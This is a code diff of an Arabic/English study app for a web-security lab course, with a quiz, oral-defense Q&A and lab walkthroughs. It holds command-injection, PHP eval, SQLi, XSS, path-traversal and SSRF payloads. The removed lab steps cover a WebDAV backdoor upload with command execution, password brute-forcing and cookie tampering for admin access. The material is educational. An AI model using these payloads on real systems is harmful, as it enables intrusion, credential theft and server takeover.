+        a: "<b>Directory Traversal</b>: التنقل بـ <code>../</code> لقراءة ملفات بره مجلد الويب. <b>LFI</b>: تضمين ملف محلي على السيرفر وعرضه/تنفيذه جوه كود التطبيق. <b>RFI</b>: إجبار السيرفر يضمّن وينفذ ملف جاي من رابط خارجي على سيرفر المهاجم."
+      },
+      {
+        q: "6. إيه الفرق بين CSRF و SSRF و Clickjacking؟",
+        a: "<b>CSRF</b>: المهاجم بيخدع <em>متصفح الضحية</em> يبعت طلب لموقع الضحية مسجل فيه. <b>SSRF</b>: المهاجم بيخدع <em>السيرفر نفسه</em> يبعت طلب لشبكة داخلية أو خدمة ورا الـ Firewall. <b>Clickjacking</b>: خداع الضحية يدوس على زرار مخفي جوه <code>iframe</code>."
+      },
+      {
+        q: "7. ليه Base64 مش تشفير؟ وإيه الحل الصح لتخزين الأسرار أو الباسوردات؟",
+        a: "<b>Base64</b> مجرد Encoding لتمثيل البيانات ومفيش فيه مفتاح سري، فأي حد يقدر يفكه فوراً. الأسرار اللي محتاجة ترجع تتقري تتشفر بـ <b>AES-256-GCM</b> على السيرفر، أما الباسوردات فتتحفظ بـ <b>One-Way Hash + Salt</b> (زي bcrypt/Argon2)."
+      },
+      {
+        q: "8. إيه هي مبادئ الحماية الخمسة (Defense-in-Depth) في ختام التقرير؟",
+        a: "(1) <b>Parameterized Interfaces</b> (Prepared Statements)، (2) <b>Context-Aware Output Encoding</b>، (3) <b>Allow-Listing Over Blacklisting</b>، (4) <b>Server-Side Authority</b> (الجلسات والصلاحيات و CSRF على السيرفر)، (5) <b>Least Privilege & Hardening</b> (تعطيل <code>allow_url_include</code> و XXE وتقليل الصلاحيات)."
+      }
+    ];
+
+    const QUIZ_DATA = [
+      {
+        q: "1. في تحدي (01) HTML Injection على مستوى Medium، إزاي قدرنا نعدي الفلتر؟",
+        opts: [
+          "باستخدام UNION SELECT",
+          "عن طريق عمل URL-Encoding للأقواس (%3C و %3E)",
+          "بتغيير Content-Type إلى image/jpeg",
+          "بإضافة علامة Pipe |"
+        ],
+        ans: 1,
+        exp: "في تحدي 01 استخدمنا الترميز `%3Ch1%3EInjected+Content%3C%2Fh1%3E` لتخطي فحص الـ Medium وعرض الوسم في الصفحة."
+      },
+      {
+        q: "2. في تحدي (02) OS Command Injection، لما الـ Medium شال `;` و `&&`، إيه اللي اشتغل؟",
+        opts: [
+          "استخدام علامة الـ Pipe `|` مثل `www.nsa.gov | ls -la`",
+          "استخدام وسم `<img onerror>`",
+          "استخدام Base64 Decode",
+          "إرسال طلب HEAD"
+        ],
+        ans: 0,
+        exp: "الـ Blacklist في مستوى Medium حذفت `;` و `&&` لكنها نسيت `|`، فالأمر التاني اتنفذ بنجاح."
+      },
+      {
+        q: "3. الدالة الخطيرة اللي بتسبب PHP Code Injection (تحدي 03) لما تاخد مدخلات المستخدم هي:",
+        opts: ["htmlspecialchars()", "eval()", "realpath()", "escapeshellarg()"],
+        ans: 1,
+        exp: "`eval()` بتقيّم النص ككود PHP قابل للتنفيذ، ولذلك تمرير `test;system('id');` ليها بيؤدي لـ RCE."
+      },
+      {
+        q: "4. في تحدي (04) SQL Injection (GET/Search)، إيه الخطوة الأولى قبل كتابة `UNION SELECT`؟",
+        opts: [
+          "تشغيل Burp Intruder على الباسورد",
+          "تحديد عدد الأعمدة في الاستعلام الأصلي باستخدام `ORDER BY`",
+          "رفع ملف shell.php",
+          "تعديل الـ Cookie إلى Admin=true"
+        ],
+        ans: 1,
+        exp: "عشان `UNION SELECT` يشتغل بدون خطأ، لازم عدد الأعمدة يطابق الاستعلام الأصلي (كانوا 7 أعمدة في تحدي 04)."
+      },
+      {
+        q: "5. أي نوع من SQL Injection بيعتمد على دالة `SLEEP(5)` وقياس زمن استجابة السيرفر؟",
+        opts: [
+          "Error-Based SQLi",
+          "Union-Based SQLi",
+          "Time-Based Blind SQLi",
+          "Boolean-Based Blind SQLi"
+        ],
+        ans: 2,
+        exp: "Time-Based Blind SQLi (تحدي 06) بيستخدم `SLEEP()` لما محتوى الصفحة ما يتغيرش بين True و False."
+      },
+      {
+        q: "6. في تحدي (10) XSS Reflected على Medium، لما `<script>` اتفلتر، استخدمنا إيه كبديل؟",
+        opts: [
+          "<img src=x onerror=alert(1)>",
+          "....//....//etc/passwd",
+          "' or '1'='1",
+          "http://127.0.0.1:80"
+        ],
+        ans: 0,
+        exp: "الـ Medium بيمسح `<script>` الحرفي، فاستخدمنا تاج `<img>` مع event handler `onerror`."
+      },
+      {
+        q: "7. في تحدي (12) Insecure DOR (Change Secret)، الفجوة كانت في:",
+        opts: [
+          "وجود Session ID في الرابط",
+          "اعتماد السيرفر على حقل `login` مخفي في جسم طلب الـ POST بدل الـ Session",
+          "عدم وجود تشفير HTTPS",
+          "تفعيل WebDAV PUT"
+        ],
+        ans: 1,
+        exp: "بمجرد تعديل `login=bee` إلى `login=admin` في الطلب المعترض بـ Burp، السيرفر غير سر المستخدم الآخر بدون تحقق."
+      },
+      {
+        q: "8. عشان نمنع Directory Traversal (تحدي 13) صح على السيرفر نستخدم:",
+        opts: [
+          "حذف كلمة `../` مرة واحدة بـ `str_replace`",
+          "Base64 Encoding للمسار",
+          "Allow-list للملفات + فحص المسار الحقيقي بـ `realpath()`",
+          "إخفاء المسار في `robots.txt`"
+        ],
+        ans: 2,
+        exp: "الحذف مرة واحدة بيتكسر بـ `....//`، والحل السليم هو Allow-list مع التحقق من المسار النهائي عبر `realpath()`."
+      },
+      {
+        q: "9. في تحدي (14)، ليه تخزين قيمة حساسة في Cookie بـ Base64 يعتبر ثغرة (A6)؟",
+        opts: [
+          "لأن Base64 تقيل على المعالج",
+          "لأن Base64 مجرد Encoding وليس Encryption وأي حد يفكه بسهولة",
+          "لأن Base64 بيسبب SQL Injection",
+          "لأن المتصفح بيمسح Base64"
+        ],
+        ans: 1,
+        exp: "Base64 لا يحتوي على مفتاح سري ويمكن فكه في لحظة بأداة مثل Burp Decoder."
+      },
+      {
+        q: "10. لتعطيل خطر Remote File Inclusion (RFI) في إعدادات PHP (`php.ini`) نوقف:",
+        opts: [
+          "allow_url_include = Off و allow_url_fopen = Off",
+          "session.use_only_cookies = 0",
+          "LIBXML_NOENT = On",
+          "HttpOnly = Off"
+        ],
+        ans: 0,
+        exp: "تعطيل `allow_url_include` و `allow_url_fopen` بيمنع السيرفر من جلب وتنفيذ ملفات من روابط خارجية."
+      },
+      {
+        q: "11. أي هجوم بيستهدف قراءة Cloud Metadata على عنوان `http://169.254.169.254/`؟",
+        opts: ["CSRF", "SSRF", "Stored XSS", "Clickjacking"],
+        ans: 1,
+        exp: "في SSRF (Lab 08 وتحدي 17) المهاجم بيجبر السيرفر يطلب عناوين داخلية مثل `127.0.0.1` أو `169.254.169.254`."
+      },
+      {
+        q: "12. إيه أنسب حماية ضد هجوم CSRF (تحدي 18)؟",
+        opts: [
+          "حفظ الـ Token جوه الـ URL",
+          "الاعتماد على Referer Header فقط",
+          "Anti-CSRF Token عشوائي مرتبط بالجلسة + SameSite Cookies",
+          "استخدام GET بدل POST لتغيير الباسورد"
+        ],
+        ans: 2,
+        exp: "Anti-CSRF Token عشوائي ومرتبط بالـ Session يتم التحقق منه على السيرفر مع `SameSite=Lax/Strict`."
+      }
+    ];
+
+    // State & Storage
+    const STORAGE_DONE = "cyber_proj_done_v1";
+    const STORAGE_THEME = "cyber_proj_theme_v1";
+    let doneSet = new Set(JSON.parse(localStorage.getItem(STORAGE_DONE) || "[]"));
+    let currentCat = "all";
+    let searchTerm = "";
+
+    function escapeHtml(str) {
+      return str
+        .replaceAll("&", "&amp;")
+        .replaceAll("<", "&lt;")
+        .replaceAll(">", "&gt;")
+        .replaceAll('"', "&quot;");
+    }
+
+    function formatInlineCode(text) {
+      return text
+        .replace(/`([^`]+)`/g, (_, c) => `<code class="inline-code">${escapeHtml(c)}</code>`)
+        .replace(/\*\*([^*]+)\*\*/g, "<strong>$1</strong>");
+    }
+
+    function copyText(btn, text) {
+      navigator.clipboard.writeText(text).then(() => {
+        const old = btn.textContent;
+        btn.textContent = "تم النسخ ✓";
+        setTimeout(() => (btn.textContent = old), 1200);
+      });
+    }
+
+    function updateProgress() {
+      const count = doneSet.size;
+      document.getElementById("progressText").textContent = `${count} / 19 تم مراجعتها`;
+      document.getElementById("progressBar").style.width = `${(count / 19) * 100}%`;
+    }
+
+    function toggleDone(num, e) {
+      if (e) e.stopPropagation();
+      if (doneSet.has(num)) doneSet.delete(num);
+      else doneSet.add(num);
+      localStorage.setItem(STORAGE_DONE, JSON.stringify([...doneSet]));
+      updateProgress();
+      renderAll19();
+    }
+
+    // Render Tab 1: Top 4 Deep Dive
+    function renderTop4() {
+      const root = document.getElementById("tab-top4");
+      let html = `
+        <div class="section-head">
+          <h3>شرح تفصيلي ومبسط لأهم 4 تحديات (التحديات 01 إلى 04)</h3>
+          <p>كل تحدي هنا مشروح خطوة بخطوة: الفكرة بالعامية البسيطة، ليه مستوى Medium اتكسر، تحليل الـ Payload رمز برمز، وكود الحماية.</p>
+        </div>
+      `;
+
+      TOP4_DEEP.forEach((c) => {
+        const payloadId = `p4-${c.num}`;
+        const codeId = `c4-${c.num}`;
+        html += `
+          <article class="deep-card">
+            <div class="deep-card-header">
+              <div class="challenge-title-wrap">
+                <div class="num-badge">${c.num}</div>
+                <div>
+                  <h4>${escapeHtml(c.title)}</h4>
+                  <div class="challenge-sub">
+                    <span class="tag primary">${escapeHtml(c.owasp)}</span>
+                    <span class="tag accent">Security: Medium</span>
+                    <span class="tag">${escapeHtml(c.labRef)}</span>
+                  </div>
+                </div>
+              </div>
+              <a class="link-btn" href="${c.video}" target="_blank" rel="noopener">🎥 فيديو الإثبات</a>
+            </div>
+
+            <div class="grid-2">
+              <div class="info-box highlight-blue">
+                <div class="box-label">💡 الفكرة ببساطة (إيه الثغرة دي؟)</div>
+                <p>${formatInlineCode(c.ideaAr)}</p>
+                <p style="margin-top:8px; color:var(--danger); font-size:0.88rem;"><strong>الخطورة:</strong> ${formatInlineCode(c.dangerAr)}</p>
+              </div>
+              <div class="info-box highlight-warn">
+                <div class="box-label">🔓 ليه حماية الـ Medium اتكسرت؟</div>
+                <p><strong>المعامل المستهدف:</strong> ${formatInlineCode(c.param)}</p>
+                <p style="margin-top:6px;">${formatInlineCode(c.mediumWhyAr)}</p>
+              </div>
+            </div>
+
+            <div class="info-box" style="margin-bottom:14px;">
+              <div class="box-label">🧪 الـ Payload المستخدم وتحليله حتة بحتة</div>
+              <div class="code-wrap">
+                <button class="copy-btn" type="button" data-copy-id="${payloadId}">نسخ</button>
+                <pre id="${payloadId}">${escapeHtml(c.payload)}</pre>
+              </div>
+              <div class="payload-parts">
+                ${c.payloadParts
+                  .map(
+                    (p) => `
+                  <div class="part-row">
+                    <span class="part-token">${escapeHtml(p.token)}</span>
+                    <span>${formatInlineCode(p.desc)}</span>
+                  </div>`
+                  )
+                  .join("")}
+              </div>
+            </div>
+
+            <div class="grid-2" style="margin-bottom:0;">
+              <div class="info-box">
+                <div class="box-label">🪜 خطوات التنفيذ في اللاب (Step-by-Step)</div>
+                <ol>
+                  ${c.stepsAr.map((s) => `<li>${formatInlineCode(s)}</li>`).join("")}
+                </ol>
+              </div>
+              <div class="info-box highlight-ok">
+                <div class="box-label">🛡️ الحماية الموصى بها (Mitigation)</div>
+                <p>${formatInlineCode(c.mitigationAr)}</p>
+                <div class="code-wrap" style="margin-bottom:0;">
+                  <button class="copy-btn" type="button" data-copy-id="${codeId}">نسخ</button>
+                  <pre id="${codeId}">${escapeHtml(c.mitigationCode)}</pre>
+                </div>
+              </div>
+            </div>
+          </article>
+        `;
+      });
+
+      root.innerHTML = html;
+      attachCopyHandlers(root);
+    }
+
+    // Render Tab 2: All 19 Challenges
+    function renderAll19() {
+      const root = document.getElementById("all19List");
+      const q = searchTerm.trim().toLowerCase();
+
+      const filtered = ALL_19.filter((c) => {
+        const matchCat = currentCat === "all" || c.cat === currentCat;
+        if (!matchCat) return false;
+        if (!q) return true;
+        const hay = `${c.num} ${c.title} ${c.owasp} ${c.param} ${c.payload} ${c.summaryAr} ${c.bypassAr}`.toLowerCase();
+        return hay.includes(q);
+      });
+
+      if (!filtered.length) {
+        root.innerHTML = `<div class="info-box">مفيش تحدي مطابق للبحث الحالي. جرّب كلمة تانية أو اختار "الكل".</div>`;
+        return;
+      }
+
+      root.innerHTML = filtered
+        .map((c) => {
+          const isDone = doneSet.has(c.num);
+          const pid = `all-p-${c.num}`;
+          return `
+            <article class="ch-card ${isDone ? "done-card" : ""}" data-num="${c.num}">
+              <div class="ch-head" onclick="this.parentElement.classList.toggle('open')">
+                <div class="ch-head-right">
+                  <div class="ch-num ${c.top4 ? "top4" : ""}">${c.num}</div>
+                  <div>
+                    <div class="ch-title">
+                      ${escapeHtml(c.title)}
+                      ${c.top4 ? '<span class="tag primary" style="margin-right:6px;">⭐ من أول 4</span>' : ""}
+                    </div>
+                    <div class="ch-mini">${escapeHtml(c.owasp)} • ${escapeHtml(c.lab)}</div>
+                  </div>
+                </div>
+                <div class="ch-head-left">
+                  <button class="done-btn ${isDone ? "checked" : ""}" type="button" onclick="toggleDone('${c.num}', event)">
+                    ${isDone ? "✓ تمت المراجعة" : "تحديد كمقروء"}
+                  </button>
+                  <span class="chev">▼</span>
+                </div>
+              </div>
+
+              <div class="ch-body">
+                <div class="grid-2">
+                  <div class="info-box">
+                    <div class="box-label">📖 الشرح ببساطة</div>
+                    <p>${formatInlineCode(c.summaryAr)}</p>
+                  </div>
+                  <div class="info-box highlight-warn">
+                    <div class="box-label">🔓 تحليل تخطي مستوى Medium</div>
+                    <p><strong>Target:</strong> ${formatInlineCode(c.param)}</p>
+                    <p style="margin-top:6px;">${formatInlineCode(c.bypassAr)}</p>
+                  </div>
+                </div>
+
+                <div class="info-box" style="margin-bottom:12px;">
+                  <div class="box-label">⚡ Payload / Technique</div>
+                  <div class="code-wrap" style="margin-bottom:0;">
+                    <button class="copy-btn" type="button" data-copy-id="${pid}">نسخ</button>
+                    <pre id="${pid}">${escapeHtml(c.payload)}</pre>
+                  </div>
+                </div>
+
+                <div class="grid-2" style="margin-bottom:10px;">
+                  <div class="info-box">
+                    <div class="box-label">🪜 خطوات الاستغلال</div>
+                    <ol>${c.stepsAr.map((s) => `<li>${formatInlineCode(s)}</li>`).join("")}</ol>
+                  </div>
+                  <div class="info-box highlight-ok">
+                    <div class="box-label">🛡️ الحماية (Mitigation)</div>
+                    <p>${formatInlineCode(c.mitigationAr)}</p>
+                  </div>
+                </div>
+
+                <a class="link-btn" href="${c.video}" target="_blank" rel="noopener">🎥 فتح فيديو الحل (Google Drive)</a>
+              </div>
+            </article>
+          `;
+        })
+        .join("");
+
+      attachCopyHandlers(root);
+    }
+
+    // Render Tab 3: Labs 1-8
+    function renderLabs() {
+      const root = document.getElementById("tab-labs");
+      let html = `
+        <div class="section-head">
+          <h3>ملخص الـ 8 لابات العملية (من ملف Labs.zip)</h3>
+          <p>تغطية مركزة وواضحة لأهم مفاهيم وأدوات كل لاب وعلاقتها بتحديات المشروع.</p>
+        </div>
+      `;
+
+      LABS_DATA.forEach((lab) => {
+        let tableHtml = "";
+        if (lab.table) {
+          tableHtml = `
+            <div class="table-wrap">
+              <table>
+                <thead>
+                  <tr>${lab.table.headers.map((h) => `<th>${escapeHtml(h)}</th>`).join("")}</tr>
+                </thead>
+                <tbody>
+                  ${lab.table.rows
+                    .map(
+                      (r) =>
+                        `<tr>${r
+                          .map((cell, idx) => `<td>${idx === 0 ? `<strong>${formatInlineCode(cell)}</strong>` : formatInlineCode(cell)}</td>`)
+                          .join("")}</tr>`
+                    )
+                    .join("")}
+                </tbody>
+              </table>
+            </div>
+          `;
+        }
+
+        html += `
+          <article class="lab-card">
+            <div class="lab-head">
+              <div>
+                <h4><span class="tag primary" style="margin-left:8px;">${escapeHtml(lab.num)}</span>${escapeHtml(lab.titleAr)}</h4>
+                <div style="font-size:0.82rem; color:var(--text-muted); margin-top:3px;" class="mono">${escapeHtml(lab.title)}</div>
+              </div>
+              <span class="tag accent">${escapeHtml(lab.linkedChallenges)}</span>
+            </div>
+            <ul class="lab-points">
+              ${lab.points.map((p) => `<li>${formatInlineCode(p)}</li>`).join("")}
+            </ul>
+            ${tableHtml}
+          </article>
+        `;
+      });
+
+      root.innerHTML = html;
+    }
+
+    // Render Tab 4: Defense Q&A + Quiz
+    function renderDefense() {
+      const root = document.getElementById("tab-defense");
+      let html = `
+        <div class="section-head">
+          <h3>أسئلة المناقشة المتوقعة (Oral Defense Q&amp;A)</h3>
+          <p>أشهر الأسئلة المقارنة والمفاهيمية اللي ممكن تتسأل فيها أثناء مناقشة المشروع مع إجابتها المختصرة بالعربي.</p>
+        </div>
+      `;
+
+      DEFENSE_QA.forEach((item) => {
+        html += `
+          <div class="qa-item">
+            <div class="qa-q">${item.q}</div>
+            <p class="qa-a">${item.a}</p>
+          </div>
+        `;
+      });
+
+      html += `
+        <div class="section-head" style="margin-top:26px;">
+          <h3>اختبار سريع على المشروع واللابات (12 سؤال)</h3>
+          <p>اختبر فهمك للتحديات الـ 19 (وخاصة أول 4) مع تصحيح فوري.</p>
+        </div>
+      `;
+
+      QUIZ_DATA.forEach((item, qi) => {
+        html += `
+          <div class="quiz-card" data-qi="${qi}">
+            <div class="quiz-q">${escapeHtml(item.q)}</div>
+            <div class="quiz-opts">
+              ${item.opts
+                .map(
+                  (opt, oi) =>
+                    `<button class="quiz-opt" type="button" onclick="answerQuiz(${qi}, ${oi}, this)">${escapeHtml(opt)}</button>`
+                )
+                .join("")}
+            </div>
+            <div class="quiz-exp" id="qexp-${qi}">${formatInlineCode(item.exp)}</div>
+          </div>
+        `;
+      });
+
+      root.innerHTML = html;
+    }
+
+    function answerQuiz(qi, oi, btn) {
+      const card = btn.closest(".quiz-card");
+      const buttons = card.querySelectorAll(".quiz-opt");
+      const correctIdx = QUIZ_DATA[qi].ans;
+
+      buttons.forEach((b, idx) => {
+        b.disabled = true;
+        if (idx === correctIdx) b.classList.add("correct");
+        else if (idx === oi) b.classList.add("wrong");
+      });
+
+      document.getElementById(`qexp-${qi}`).classList.add("show");
+    }
+
+    function attachCopyHandlers(scope) {
+      scope.querySelectorAll("[data-copy-id]").forEach((btn) => {
+        btn.addEventListener("click", () => {
+          const target = document.getElementById(btn.dataset.copyId);
+          if (target) copyText(btn, target.textContent);
+        });
+      });
+    }
+
+    // Tabs Navigation
+    document.querySelectorAll(".tab-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        document.querySelectorAll(".tab-btn").forEach((b) => b.classList.remove("active"));
+        btn.classList.add("active");
+        const tab = btn.dataset.tab;
+        ["top4", "all19", "labs", "defense"].forEach((t) => {
+          document.getElementById(`tab-${t}`).classList.toggle("hidden", t !== tab);
+        });
+        window.scrollTo({ top: 0, behavior: "smooth" });
+      });
     });
-    list.appendChild(card);
-  });
-}
 
-let state={};
-function answer(qi,oi,correctIdx,optsDiv){
-  if(state[qi]!==undefined) return;
-  state[qi]=oi;
-  const btns=optsDiv.querySelectorAll('.opt');
-  btns.forEach((b,i)=>{
-    b.disabled=true;
-    if(i===correctIdx) b.classList.add('correct');
-    else if(i===oi) b.classList.add('wrong');
-  });
-  document.getElementById('exp-'+qi).classList.add('show');
-  updateScore();
-}
-function updateScore(){
-  const answered=Object.keys(state).length;
-  let correct=0;
-  Object.keys(state).forEach(k=>{ if(state[k]===Q[k][3]) correct++; });
-  document.getElementById('score-num').textContent=correct;
-  document.getElementById('answered-num').textContent=answered;
-}
-document.getElementById('restart-btn').onclick=()=>{
-  state={};
-  renderQuiz();
-  updateScore();
-};
-renderQuiz();
-
-document.querySelectorAll('.tab').forEach(t=>{
-  t.onclick=()=>{
-    document.querySelectorAll('.tab').forEach(x=>x.classList.remove('active'));
-    document.querySelectorAll('.view').forEach(x=>x.classList.remove('active'));
-    t.classList.add('active');
-    document.getElementById(t.dataset.view).classList.add('active');
-  };
-});
-
-const LABS=[
-{id:"lab1",name:"Lab 1 — Intro & HTTP",title:"Lab 1: Introduction to Web App Security & HTTP",note:"Lab 1 is mostly theory (no hands-on exercises) — it covers how the web, HTTP, and HTTPS work, so you understand the basics before the practical labs.",steps:[
-"Lab 1 has no hands-on steps. It explains background ideas you will use in the other labs: the CIA triad, types of hackers, OWASP Top 10, how client-server apps work, and the parts of an HTTP request and response.",
-"Key idea to remember: every HTTP request has a method (GET, POST...), a URL, headers, and sometimes a body. Every response has a status code (like 200 or 404), headers, and a body.",
-"Key idea to remember: HTTPS just means HTTP running over an encrypted connection (SSL/TLS), so data can't be read or changed in transit."
-]},
-{id:"lab2",name:"Lab 2 — Proxies & Methods",title:"Lab 2: Web Proxies & HTTP Method Enumeration",note:"This lab has several small hands-on parts. Each one is listed below in plain steps.",steps:[
-"<b>Part A — Sending requests with curl (basic home page):</b>",
-"Open a terminal and send a normal GET request to the target: <code>curl -v -X GET 192.X.Y.3</code>. This just asks the server for the home page.",
-"Send a HEAD request the same way, replacing GET with HEAD: <code>curl -v -X HEAD 192.X.Y.3</code>. HEAD gets only the headers, not the page content.",
-"<b>Hands-On 1 — solved:</b>",
-"Send an OPTIONS request: <code>curl -v -X OPTIONS 192.X.Y.3</code>. The response's Allow header lists which methods the server accepts on the home page.",
-"Send a POST request: <code>curl -v -X POST 192.X.Y.3</code>. On this target, POST is not accepted on the home page.",
-"Send a PUT request: <code>curl -v -X PUT 192.X.Y.3</code>. PUT is also not accepted directly on the home page — it only works on paths where Webdav is enabled, like /uploads (see Part C below).",
-"<b>Part B — Finding hidden folders:</b>",
-"Run <code>dirb http://192.X.Y.3</code> to scan the site for hidden directories. The tool reported folders like css, img, js, mail, uploads and vendor.",
-"<b>Part C — Attacking the uploads folder with curl:</b>",
-"Check what's currently inside the /uploads directory by browsing to it.",
-"Send an OPTIONS request to /uploads to see which methods are allowed there: <code>curl -v -X OPTIONS 192.X.Y.3/uploads/</code>.",
-"Because the server has the Webdav module enabled, files can be uploaded using PUT. Upload a backdoor script: <code>curl http://192.X.Y.3/uploads/ --upload-file simple-backdoor.php</code>.",
-"Confirm the file is now in /uploads by checking the folder again.",
-"Visit the uploaded file's URL with a command added, e.g. <code>.../uploads/simple-backdoor.php?cmd=whoami</code>, to run a command on the server.",
-"Clean up by deleting the file with DELETE: <code>curl -v -X DELETE 192.X.Y.3/uploads/simple-backdoor.php</code>.",
-"Check the folder one more time to confirm the file is gone.",
-"<b>Part D — Using Burp Suite as a proxy:</b>",
-"Set the FoxyProxy browser extension to route traffic through Burp Suite.",
-"Start Burp, then reload the target page in the browser. The request gets intercepted by Burp.",
-"Right-click the intercepted request and send it to the Repeater tab, so you can resend/edit it manually.",
-"In Repeater, try sending the request with different methods one at a time: GET, HEAD, OPTIONS, and POST — and note the response for each (POST was not allowed in this case).",
-"Try logging in with the wrong credentials via a POST request to login.php — you'll get a 200 OK response (login failed, but page loaded).",
-"Try logging in with the correct credentials — you should get a 302 Found redirect to index.php, meaning login succeeded.",
-"<b>Hands-On 2 — solved:</b>",
-"In Burp Repeater, change the request method to PUT, set the path to /uploads/hello.txt, and set the request body to 'Hello World', then send it. The server returns a success response and the file is uploaded.",
-"Check the /uploads directory listing — hello.txt now appears in it, confirming the upload worked.",
-"Send a GET request to /uploads/hello.txt in Repeater to view its content. The response body shows 'Hello World'.",
-"Change the method to DELETE and send the request to /uploads/hello.txt. The server confirms the file was deleted.",
-"Check the /uploads directory listing again — hello.txt is no longer there, confirming the deletion worked."
-]},
-{id:"lab3",name:"Lab 3 — Auth & Access Control",title:"Lab 3: Authentication Vulnerabilities & Broken Access Control",note:"This lab has four hands-on parts: a password brute-force attack, a username-enumeration attack, and two access-control bypass exercises.",steps:[
-"<b>Part A — Brute-forcing a password (bWAPP):</b>",
-"Go to the login page, enter the username 'bee' with a wrong password, and submit.",
-"Send that failed login request to Burp Intruder.",
-"In the Positions tab, clear the existing positions, set the attack type to Sniper, then mark only the password field as the position to test.",
-"On the Payloads tab, choose Brute Forcer as the payload type (so Burp tries many password combinations automatically).",
-"Set up a Grep Match rule to flag responses containing the text that appears on a failed login, so you can easily spot the one response that's different.",
-"Start the attack, then check the results: sort by response length and look for the one response that doesn't match the 'invalid credentials' pattern — that's the correct password.",
-"<b>Part B — Hands-On 1: Username enumeration via different error messages:</b>",
-"Submit a wrong username and password on the login page while Burp is capturing traffic, then send that POST /login request to Intruder.",
-"In Positions, clear everything, then mark only the username value as the payload position.",
-"On Payloads, paste in a list of candidate usernames, then start the attack.",
-"Compare the response lengths: most say 'Invalid username', but one says 'Incorrect password' instead — that different response reveals a valid username.",
-"Go back to Positions, keep that valid username fixed, and this time mark the password field as the position instead.",
-"Paste in a list of candidate passwords and start the attack again.",
-"Look at the Status column: one request gets a 302 response (success) while the rest get 200 (failure) — that payload is the correct password.",
-"Log in with the username and password you found to finish the lab.",
-"<b>Part C — Live Lab: changing your role through a cookie:</b>",
-"Try to browse to /admin directly — access is denied.",
-"Go to the login page with Burp's intercept turned on, including intercepting the response.",
-"Log in normally and forward the request through Burp.",
-"Look at the login response: it sets a cookie like Admin=false. Change that value to Admin=true before letting the response continue.",
-"Reload the admin panel — you should now have access. Use it to delete the target user (carlos).",
-"<b>Part D — Hands-On 2: changing your role through the profile form:</b>",
-"Log in with the given account and open your account/profile page.",
-"Use the 'update email' feature to change your email address, and notice the response includes your current role ID.",
-"Send that email-update request to Burp Repeater.",
-"Edit the JSON body to add \"roleid\":2, then resend the request.",
-"Check the response — your roleid should now show as 2, meaning you escalated your own privilege.",
-"Browse to /admin and delete the target user (carlos) to complete the lab."
-]},
-{id:"lab4",name:"Lab 4 — XSS",title:"Lab 4: Cross-Site Scripting (XSS)",note:"This lab walks through two hands-on XSS exercises: Reflected XSS and Stored XSS.",steps:[
-"<b>Part A — Reflected XSS (GET-based form):</b>",
-"Type any text into the FirstName and LastName fields, submit, and look at how the values appear in the page URL.",
-"Now enter a script payload instead of normal text in those fields, for example: <code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code> or <code>&lt;script&gt;alert(\"XSS\")&lt;/script&gt;</code>.",
-"Click the submit/Go button and watch what happens — if the page is vulnerable, a popup box will appear, proving your script ran in the browser.",
-"<b>Part B — Stored XSS (Blog):</b>",
-"Add a normal blog entry first (make sure the 'Add' option is selected) and submit it — confirm your entry now appears in the list.",
-"Add a new entry, but this time use a script payload as the content, such as: <code>&lt;script&gt;alert(\"XSS\");document.write(document.cookie)&lt;/script&gt;</code>.",
-"Submit it and check the output — you'll see both your earlier normal entry and the result of the new script running (for example, the page's cookie being written out).",
-"Select the 'show all' option and submit again — notice the script executes again, which proves it was saved on the server (stored), not just shown once.",
-"If you select both 'Add' and 'Delete' together and submit, notice the output still appears but the entries aren't actually deleted — showing a logic quirk in how the form handles combined actions.",
-"<b>Why this matters:</b> in Reflected XSS the payload only runs once, right after you submit it. In Stored XSS, the payload is saved and will run again for every future visitor who views that page — making it more dangerous."
-]}
-];
-
-function renderLabs(){
-  const nav=document.getElementById('lab-nav');
-  const content=document.getElementById('lab-content');
-  nav.innerHTML='';
-  content.innerHTML='';
-  LABS.forEach((lab,i)=>{
-    const chip=document.createElement('button');
-    chip.className='lchip'+(i===0?' active':'');
-    chip.textContent=lab.name;
-    chip.onclick=()=>{
-      document.querySelectorAll('.lchip').forEach(c=>c.classList.remove('active'));
-      document.querySelectorAll('.labsec').forEach(s=>s.classList.remove('active'));
-      chip.classList.add('active');
-      document.getElementById('sec-'+lab.id).classList.add('active');
-    };
-    nav.appendChild(chip);
-
-    const sec=document.createElement('div');
-    sec.className='labsec'+(i===0?' active':'');
-    sec.id='sec-'+lab.id;
-    let html=`<h2 class="ltitle">${lab.title}</h2><div class="exbox">${lab.note}</div>`;
-    lab.steps.forEach((s,si)=>{
-      html+=`<div class="step"><div class="stepnum">${si+1}</div><div class="steptxt">${s}</div></div>`;
+    // Filters & Search
+    document.getElementById("searchInput").addEventListener("input", (e) => {
+      searchTerm = e.target.value;
+      renderAll19();
     });
-    sec.innerHTML=html;
-    content.appendChild(sec);
-  });
-}
-renderLabs();
-</script>
+
+    document.querySelectorAll(".filter-pill").forEach((pill) => {
+      pill.addEventListener("click", () => {
+        document.querySelectorAll(".filter-pill").forEach((p) => p.classList.remove("active"));
+        pill.classList.add("active");
+        currentCat = pill.dataset.cat;
+        renderAll19();
+      });
+    });
+
+    // Theme Toggle
+    const themeBtn = document.getElementById("themeToggle");
+    function applyTheme(mode) {
+      document.documentElement.classList.toggle("dark", mode === "dark");
+      themeBtn.textContent = mode === "dark" ? "☀️ الوضع الفاتح" : "🌙 الوضع الليلي";
+      localStorage.setItem(STORAGE_THEME, mode);
+    }
+
+    themeBtn.addEventListener("click", () => {
+      const next = document.documentElement.classList.contains("dark") ? "light" : "dark";
+      applyTheme(next);
+    });
+
+    // Init
+    applyTheme(localStorage.getItem(STORAGE_THEME) || "light");
+    updateProgress();
+    renderTop4();
+    renderAll19();
+    renderLabs();
+    renderDefense();
+  </script>
 </body>
 </html>
